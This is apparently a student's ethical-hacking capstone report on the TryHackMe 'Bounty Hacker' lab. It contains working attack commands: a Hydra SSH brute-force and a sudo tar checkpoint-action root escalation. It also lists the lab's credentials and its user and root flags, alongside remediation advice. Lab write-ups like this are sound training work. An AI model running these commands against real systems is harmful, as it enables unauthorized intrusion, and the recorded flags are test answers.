@@ -1,0 +1,412 @@
+# PENETRATION TESTING CAPSTONE REPORT
+## Ethical Hacking Internship — Week 6 | Task 18: Full Penetration Test & Professional Report
+
+**Lead Penetration Tester:** Aobakwe Mokgothu Kugombo  
+**Username:** @aobakwe  
+**Student ID:** TBS-2026-1041  
+**Batch:** Batch B-503 — TechBiz Academy  
+**Assessment Date:** November 25, 2026  
+**Target Environment:** TryHackMe — Bounty Hacker  
+**Target IP Address:** `10.112.191.27`
+
+---
+
+## 1. Executive Summary
+
+A start-to-finish black-box penetration test was conducted against the TryHackMe target machine **Bounty Hacker** (`10.112.191.27`). The assessment followed a structured penetration-testing methodology covering reconnaissance, scanning, enumeration, exploitation and privilege escalation.
+
+Four security weaknesses were identified:
+
+1. Anonymous FTP access exposed files containing a valid username and candidate password list.
+2. A weak SSH password allowed initial access as the user `lin`.
+3. An overly permissive `sudo` rule allowed the `tar` binary to be executed as root, enabling privilege escalation.
+4. An unencrypted HTTP service exposed web content and information useful during reconnaissance.
+
+The weaknesses were chained to obtain initial SSH access and subsequently escalate privileges to `root`.
+
+**Overall Risk Rating: CRITICAL**
+
+The most significant issue was the unrestricted root execution permission granted to `/bin/tar`. This allowed a user-level account to obtain full administrative control of the target system.
+
+## 2. Assessment Methodology
+
+The assessment followed five main stages.
+
+### 2.1 Reconnaissance and Port Scanning
+
+Nmap was used to identify active network services and their versions.
+
+```bash
+nmap -sC -sV 10.112.191.27
+```
+
+### 2.2 Service Enumeration
+
+The exposed FTP, SSH and HTTP services were inspected to identify misconfigurations, accessible files and information disclosure.
+
+### 2.3 Exploitation and Initial Access
+
+The anonymous FTP service exposed a candidate password list. Hydra was used with the enumerated username and recovered list to identify the SSH password for `lin`.
+
+### 2.4 Post-Exploitation and Privilege Escalation
+
+After obtaining an SSH session, local `sudo` privileges were inspected using:
+
+```bash
+sudo -l
+```
+
+The permitted execution of `/bin/tar` as root was abused using a GTFOBins technique to obtain an elevated shell.
+
+### 2.5 Validation
+
+The assessment verified the user-level and root-level flags and confirmed the resulting privilege level using `whoami`.
+
+## 3. Summary of Findings and Severity Matrix
+
+| ID | Vulnerability finding | Affected service | Severity | Status |
+|---|---|---|---|---|
+| F-01 | Privilege escalation through sudo misconfiguration (`tar`) | Local OS / sudoers | **CRITICAL** | Exploited |
+| F-02 | Weak user password vulnerable to brute-force | SSH — TCP 22 | **HIGH** | Exploited |
+| F-03 | Anonymous FTP login and sensitive file exposure | FTP — TCP 21 | **HIGH** | Exploited |
+| F-04 | Unencrypted HTTP service and information disclosure | HTTP — TCP 80 | **LOW** | Verified |
+
+## 4. Detailed Technical Findings and Evidence
+
+### 4.1 Finding F-03: Anonymous FTP Access Exposing a Password Wordlist
+
+**Severity:** HIGH  
+**Affected service:** FTP — TCP 21
+
+**Description**
+
+The `vsftpd` service permitted anonymous authentication without a password. Two files, `task.txt` and `locks.txt`, were available in the public FTP directory.
+
+Inspection of `task.txt` revealed the valid system username `lin`. The `locks.txt` file contained candidate passwords that could be used during subsequent authentication testing.
+
+**Commands executed**
+
+```bash
+ftp 10.112.191.27
+
+# Logged in as anonymous
+
+get task.txt
+get locks.txt
+```
+
+**Evidence placeholder**
+
+[Insert Nmap scan results and anonymous FTP login showing `task.txt` and `locks.txt`.]
+
+*Figure 1: Service enumeration through Nmap and retrieval of files from anonymous FTP.*
+
+**Security impact**
+
+Anonymous access to sensitive files exposed information that supported credential attacks against another service. The FTP configuration therefore contributed directly to the compromise chain.
+
+### 4.2 Finding F-02: Weak SSH Credentials Allowing Initial Access
+
+**Severity:** HIGH  
+**Affected service:** SSH — TCP 22
+
+**Description**
+
+The username `lin` was identified during FTP enumeration. Hydra was then used with the recovered `locks.txt` password list to audit SSH authentication.
+
+The password `RedDr4gonSynd1cat3` was recovered, allowing an interactive SSH session as `lin`.
+
+The user flag was located on the desktop.
+
+**Commands executed**
+
+```bash
+hydra -l lin -P locks.txt ssh://10.112.191.27
+
+ssh lin@10.112.191.27
+
+cat user.txt
+```
+
+**Recovered credentials**
+
+- Username: `lin`
+- Password: `RedDr4gonSynd1cat3`
+
+**User flag**
+
+```text
+THM{CR1M3_SyNd1C4T3}
+```
+
+**Evidence placeholder**
+
+[Insert Hydra SSH password recovery output, SSH login and terminal showing `user.txt`.]
+
+*Figure 2: Credential recovery with Hydra and initial shell access as user `lin`.*
+
+**Security impact**
+
+The weak SSH password enabled an attacker with access to the candidate password list to gain an authenticated shell on the target system.
+
+### 4.3 Finding F-01: Root Privilege Escalation Through the Sudo `tar` Binary
+
+**Severity:** CRITICAL  
+**Affected component:** Local operating system / sudoers configuration
+
+**Description**
+
+After obtaining access as `lin`, local sudo privileges were inspected.
+
+The output of `sudo -l` showed that the user could execute `/bin/tar` as root. The `tar` binary supports checkpoint actions that can execute commands. This capability was used to escape the intended restricted execution and obtain an elevated shell.
+
+**Commands executed**
+
+Inspect permitted sudo commands:
+
+```bash
+sudo -l
+```
+
+Recorded output:
+
+```text
+User lin may run the following commands on ip-10-112-191-27: (root) /bin/tar
+```
+
+Execute the privilege-escalation technique:
+
+```bash
+sudo tar -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/sh
+```
+
+Verify the resulting privilege level and retrieve the root flag:
+
+```bash
+whoami && cat /root/root.txt
+```
+
+**Recorded result**
+
+```text
+root
+THM{80UN7Y_h4cK3r}
+```
+
+**Root flag**
+
+```text
+THM{80UN7Y_h4cK3r}
+```
+
+**Evidence placeholder**
+
+[Insert `sudo -l` output, the elevated shell, `whoami` showing `root`, and the contents of `root.txt`.]
+
+*Figure 3: Privilege escalation to root through misconfigured sudo permissions on `/bin/tar`.*
+
+**Security impact**
+
+This weakness allowed a user with limited privileges to obtain full root access. An attacker could consequently read or modify protected files, access sensitive system data, alter system configuration and establish persistence.
+
+### 4.4 Finding F-04: Unencrypted HTTP Service and Information Disclosure
+
+**Severity:** LOW  
+**Affected service:** HTTP — TCP 80
+
+**Description**
+
+Port 80 hosted an Apache HTTP web server using unencrypted HTTP.
+
+The static web page referenced characters from Cowboy Bebop, including Spike, Jet, Faye and Edward. Although no direct web exploit was required for initial access, publicly exposed content and references can provide information useful during reconnaissance and targeted wordlist construction.
+
+**Commands executed**
+
+```bash
+nmap -sC -sV -p 80 10.112.191.27
+
+curl -I http://10.112.191.27
+```
+
+**Evidence placeholder**
+
+[Insert the Nmap port 80 service result and HTTP response headers from `curl -I`.]
+
+**Security impact**
+
+Unencrypted HTTP does not protect information in transit from interception or modification by an attacker positioned on the network path. Publicly exposed web content can also provide useful reconnaissance information.
+
+### 4.5 TryHackMe Room Completion Verification
+
+The supplied assessment records the following room completion results:
+
+| Room | Recorded completion |
+|---|---:|
+| Bounty Hacker | 100% |
+| Vulnversity | 100% |
+| Basic Pentesting | 100% |
+
+**Evidence placeholder**
+
+[Insert TryHackMe Bounty Hacker screenshot showing 100% room progress and profile username `@aobakwe`.]
+
+*Figure 4: TryHackMe Bounty Hacker room completion evidence.*
+
+[Insert the relevant completion screenshots for Vulnversity and Basic Pentesting if required.]
+
+## 5. Remediation Roadmap
+
+### 5.1 F-01 — Restrict Sudoers Privileges
+
+**Priority:** Immediate
+
+- Remove unrestricted `/bin/tar` execution permissions from the `sudoers` configuration for `lin`.
+- Review all sudo permissions for non-administrative accounts.
+- Apply the principle of least privilege.
+- Avoid granting unrestricted access to binaries capable of executing arbitrary commands.
+
+### 5.2 F-02 — Enforce Strong Passwords and Key-Based SSH
+
+**Priority:** Immediate
+
+- Rotate the compromised `lin` password.
+- Require long, unique and high-entropy passwords where password authentication remains enabled.
+- Prefer SSH public-key authentication.
+- Where operationally appropriate, disable SSH password authentication using:
+
+```text
+PasswordAuthentication no
+```
+
+- Deploy Fail2Ban or equivalent monitoring and rate-limiting controls.
+- Monitor repeated authentication failures and unusual login activity.
+
+### 5.3 F-03 — Disable Anonymous FTP
+
+**Priority:** Short-term
+
+- Disable anonymous FTP access.
+- For a vsftpd deployment, configure:
+
+```text
+anonymous_enable=NO
+```
+
+- Remove sensitive files such as `task.txt` and `locks.txt` from publicly accessible directories.
+- Restrict file access using appropriate filesystem permissions.
+- Migrate file transfers to encrypted SFTP.
+
+### 5.4 F-04 — Harden the Web Service and Enforce HTTPS
+
+**Priority:** Long-term
+
+- Remove unnecessary public web content.
+- Disable unnecessary server version disclosure.
+- Configure HTTPS using valid TLS certificates.
+- Redirect HTTP traffic on TCP port 80 to HTTPS on TCP port 443.
+- Review web server configuration and headers for unnecessary information disclosure.
+
+## 6. Career and Freelancing Portfolio Setup — Compulsory Proof
+
+### 6.1 Fiverr Seller Profile and Four Published Gigs
+
+The following four cybersecurity service gigs are listed in the supplied portfolio requirements:
+
+**Gig 1: Web Application Penetration Testing / VAPT**
+
+Service focus: Web application security testing and vulnerability assessment.
+
+**Gig 2: Cyber Security and Vulnerability Assessment Report Writing**
+
+Service focus: Professional security findings, risk analysis and remediation reports.
+
+**Gig 3: Network / System Security Hardening and SOC Monitoring Setup**
+
+Service focus: System hardening, security configuration and monitoring.
+
+**Gig 4: Website Security Audit (OWASP Top 10) and Bug Fixing**
+
+Service focus: Website security assessment and remediation support.
+
+**Evidence placeholder**
+
+[Insert Fiverr dashboard/profile screenshot showing all four gigs with their published status.]
+
+*Figure 5: Four published cybersecurity service gigs on Fiverr.*
+
+### 6.2 Freelancer.com Completed Profile and Skill Tests
+
+The portfolio requirement calls for a completed Freelancer.com profile showing:
+
+- Profile photograph.
+- Professional biography.
+- Relevant cybersecurity skills.
+- Completed skill test(s).
+
+**Evidence placeholder**
+
+[Insert Freelancer.com profile screenshot showing the completed profile, photograph, biography, skills and completed skill assessment(s).]
+
+*Figure 6: Completed Freelancer.com professional profile and verified skill assessment.*
+
+## 7. Overall Risk Assessment
+
+The overall assessment is rated **CRITICAL** because the identified weaknesses formed a chain that resulted in complete root-level compromise.
+
+The most serious finding was the sudo misconfiguration involving `/bin/tar`. The anonymous FTP exposure and weak SSH credentials provided the initial access path, while the permissive sudo rule allowed escalation to full administrative control.
+
+| Finding | Risk | Primary business/security consequence |
+|---|---|---|
+| F-01 — Sudo `tar` misconfiguration | Critical | Full root-level system compromise |
+| F-02 — Weak SSH password | High | Unauthorized authenticated access |
+| F-03 — Anonymous FTP exposure | High | Disclosure of usernames and candidate passwords |
+| F-04 — Unencrypted HTTP | Low | Traffic interception and reconnaissance exposure |
+
+## 8. Conclusion
+
+The Bounty Hacker assessment demonstrated a complete penetration-testing workflow, from initial reconnaissance and service enumeration through credential recovery, SSH access and privilege escalation.
+
+Anonymous FTP access exposed files that revealed the username `lin` and supplied candidate passwords. Hydra identified the weak SSH password, enabling initial access. Subsequent inspection of local sudo permissions revealed that `/bin/tar` could be executed as root, allowing the assessment to obtain a root shell.
+
+The assessment recorded successful retrieval of both the user and root flags:
+
+- User flag: `THM{CR1M3_SyNd1C4T3}`
+- Root flag: `THM{80UN7Y_h4cK3r}`
+
+The findings demonstrate the importance of restricting anonymous file access, enforcing strong authentication, applying least-privilege sudo policies and protecting web traffic with encryption.
+
+The portfolio section also records the four Fiverr cybersecurity gig requirements and the Freelancer.com profile and skill-test evidence requirements.
+
+## 9. Final Evidence Checklist
+
+### Technical penetration-testing evidence
+
+- [ ] Figure 1: Nmap scan and anonymous FTP file retrieval.
+- [ ] Figure 2: Hydra SSH recovery and successful login as `lin`.
+- [ ] Figure 2: User flag evidence.
+- [ ] Figure 3: `sudo -l` output showing `/bin/tar`.
+- [ ] Figure 3: Root shell verification using `whoami`.
+- [ ] Figure 3: Root flag evidence.
+- [ ] Figure 4: Bounty Hacker room completion screenshot.
+- [ ] Vulnversity completion screenshot.
+- [ ] Basic Pentesting completion screenshot.
+
+### Professional portfolio evidence
+
+- [ ] Figure 5: Fiverr dashboard showing all four gigs published.
+- [ ] Figure 6: Completed Freelancer.com profile.
+- [ ] Freelancer.com skill-test completion evidence.
+
+### Submission details
+
+**Lead Penetration Tester:** Aobakwe Mokgothu Kugombo  
+**Username:** @aobakwe  
+**Student ID:** TBS-2026-1041  
+**Batch:** B-503 — TechBiz Academy  
+**Internship:** Ethical Hacking Internship  
+**Week:** 6  
+**Task:** 18 — Full Penetration Test and Professional Report  
+**Assessment Date:** November 25, 2026  
+**Target:** TryHackMe — Bounty Hacker  
+**Target IP:** `10.112.191.27`  
+**Overall Risk Rating:** CRITICAL
